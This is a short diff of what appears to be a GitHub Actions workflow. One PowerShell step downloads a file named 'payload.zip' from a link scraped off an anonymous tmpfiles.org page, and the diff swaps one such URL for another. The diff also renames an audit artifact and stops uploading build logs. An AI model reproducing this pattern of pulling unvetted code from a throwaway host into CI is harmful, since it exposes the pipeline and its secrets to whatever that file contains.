@@ -25,7 +25,7 @@ jobs:
         shell: pwsh
         run: |
           $ErrorActionPreference = 'Stop'
-          $page = (Invoke-WebRequest -Uri 'https://tmpfiles.org/whAA4AEFHi1d/prefire176a.zip' -UseBasicParsing).Content
+          $page = (Invoke-WebRequest -Uri 'https://tmpfiles.org/wjA74lpL6Kn0/prefire176b.zip' -UseBasicParsing).Content
           $m = [regex]::Match($page, 'https://tmpfiles\.org/dl/[^"]+')
           if (-not $m.Success) { throw 'Payload link not found' }
           Invoke-WebRequest -Uri $m.Value -OutFile 'payload.zip' -UseBasicParsing
@@ -78,10 +78,9 @@ jobs:
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: audit176-out
+          name: audit176b-out
           path: |
             audit-out
             selftest.txt
             autotest.txt
-            build/**/*.log
           if-no-files-found: warn
